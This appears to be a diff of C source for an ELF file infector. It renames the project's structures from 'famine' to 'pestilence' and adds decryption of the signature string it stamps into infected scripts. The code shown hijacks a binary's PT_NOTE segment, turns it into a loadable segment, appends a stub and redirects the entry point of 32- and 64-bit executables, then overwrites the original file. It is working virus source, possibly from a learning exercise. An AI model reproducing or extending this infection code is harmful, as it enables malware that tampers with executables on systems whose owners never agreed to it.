@@ -1,16 +1,16 @@
-#include <ft_famine.h>
+#include <ft_pestilence.h>
 #include "stub_code64.h"
 #include "stub_code32.h"
 /* ------------------------------------------------------------------------- */
 /* Class-specific stages: they read/write the real Elf32 / Elf64 structs     */
 /* from binary->buffer (or p->target_file) and store results in the shared   */
-/*  t_famine.                                                                */
+/*  t_pestilence.                                                                */
 /* These are the only functions that must exist in a 32- and a 64-bit form.  */
 /* ------------------------------------------------------------------------- */
 
 // Redirect the entry point to the stub and turn the hijacked PT_NOTE into the
 // stub's PT_LOAD.
-static void patch_elf64(t_famine *p)
+static void patch_elf64(t_pestilence *p)
 {
     Elf64_Ehdr *eh = (Elf64_Ehdr *)p->target_file;
     Elf64_Phdr *ph = (Elf64_Phdr *)(p->target_file + eh->e_phoff);
@@ -28,7 +28,7 @@ static void patch_elf64(t_famine *p)
     ptnote->p_align  = PAGE;
 }
 
-static void patch_elf32(t_famine *p)
+static void patch_elf32(t_pestilence *p)
 {
     Elf32_Ehdr *eh = (Elf32_Ehdr *)p->target_file;
     Elf32_Phdr *ph = (Elf32_Phdr *)(p->target_file + eh->e_phoff);
@@ -53,7 +53,7 @@ static void patch_elf32(t_famine *p)
 
 // Build the output image: copy the original binary unchanged, then append the
 // stub at the PAGE-aligned end of the image.
-static bool assemble_output(t_famine *p)
+static bool assemble_output(t_pestilence *p)
 {
     size_t image_size = (size_t)p->binary->file_size;
 
@@ -72,7 +72,7 @@ static bool assemble_output(t_famine *p)
 }
 
 // Write the new binary in one shot
-static bool write_output(t_famine *p, const char *path)
+static bool write_output(t_pestilence *p, const char *path)
 {
     int fd = open(path, O_WRONLY | O_TRUNC, 0755);
     if(fd == -1)
@@ -94,7 +94,7 @@ static bool write_output(t_famine *p, const char *path)
 // Pipeline: hijack a PT_NOTE, drop the stub past the image, redirect the entry.
 int infects_64(t_binary *binary, char *full_path)
 {
-    t_famine p = {0};
+    t_pestilence p = {0};
     p.binary = binary;
     if(!elf64_parser(&p))
         return free_packer(&p, 1);
@@ -110,7 +110,7 @@ int infects_64(t_binary *binary, char *full_path)
 
 int infects_32(t_binary *binary, char *full_path)
 {
-    t_famine p = {0};
+    t_pestilence p = {0};
     p.binary = binary;
     if(!elf32_parser(&p))
         return free_packer(&p, 1);
@@ -126,16 +126,20 @@ int infects_32(t_binary *binary, char *full_path)
 
 int infects_script(t_binary *binary, char *full_path)
 {
-    t_famine p      = {0};
+    t_pestilence p      = {0};
     p.binary        = binary;
-    p.target_size   = p.binary->file_size + strlen(FAMINE) + 2;
+    p.target_size   = p.binary->file_size + strlen(PESTILENCE) + 2;
     p.target_file   = ft_calloc(1, p.target_size);
     
     if(!p.target_file)
         return(free_packer(&p, 1));
     ft_memcpy(p.target_file, p.binary->buffer, p.binary->file_size);
     ft_memcpy(p.target_file + p.binary->file_size, "\n#", 2);
-    ft_memcpy(p.target_file + p.binary->file_size + 2, FAMINE, strlen(FAMINE));
+    char *str = str_decrypt(PESTILENCE);
+    if(!str)
+        return free_packer(&p, 1);
+    ft_memcpy(p.target_file + p.binary->file_size + 2, str, strlen(PESTILENCE));
+    free(str);
     if(!write_output(&p, full_path))
         return free_packer(&p, 1);
     return free_packer(&p, 0);
